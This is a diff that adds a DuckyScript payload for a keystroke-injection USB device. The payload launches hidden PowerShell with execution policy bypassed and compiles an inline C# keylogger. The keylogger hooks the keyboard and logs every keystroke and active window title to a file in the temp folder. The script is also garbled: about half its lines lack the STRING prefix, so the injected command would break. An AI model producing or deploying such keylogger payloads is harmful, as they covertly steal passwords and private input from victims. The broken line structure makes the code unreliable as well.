@@ -1,0 +1,38 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$c=@'
+using System;using System.IO;using
+STRING  System.Text;using System.Runtime.InteropServices;
+public class K2{
+[DllImport("user32")]static
+STRING  extern IntPtr SetWindowsHookEx(int id,Del d,IntPtr m,uint t);
+[DllImport("user32")]static
+STRING  extern IntPtr CallNextHookEx(IntPtr h,int c,IntPtr w,IntPtr l);
+[DllImport("user32")]static
+STRING  extern IntPtr GetForegroundWindow();
+[DllImport("user32")]static extern int
+STRING  GetWindowText(IntPtr h,StringBuilder s,int n);
+[DllImport("kernel32")]static extern IntPtr
+STRING  GetModuleHandle(string n);
+delegate IntPtr Del(int c,IntPtr w,IntPtr l);static Del cb;static
+STRING  StreamWriter sw;static IntPtr hk;static IntPtr last;
+public static void Start(string f){sw=new
+STRING  StreamWriter(f,true);cb=OnK;hk=SetWindowsHookEx(13,cb,GetModuleHandle(null),0);
+System.Windows
+STRING .Forms.Application.Run();}
+static
+STRING  IntPtr OnK(int c,IntPtr w,IntPtr l){if(c==0){var
+STRING  fg=GetForegroundWindow();
+if(fg!=last){last=fg;var s=new
+STRING  StringBuilder(256);GetWindowText(fg,s,256);sw.Write("\n["+s+"]\n");sw.Flush();}
+int
+STRING  k=Marshal.ReadInt32(l);sw.Write(((char)k).ToString());sw.Flush();}
+return
+STRING  CallNextHookEx(hk,c,w,l);}
+}
+'@
+Add-Type $c -ReferencedAssemblies
+STRING  System.Windows.Forms;[K2]::Start($env:TEMP+'\kw.txt')"
+ENTER
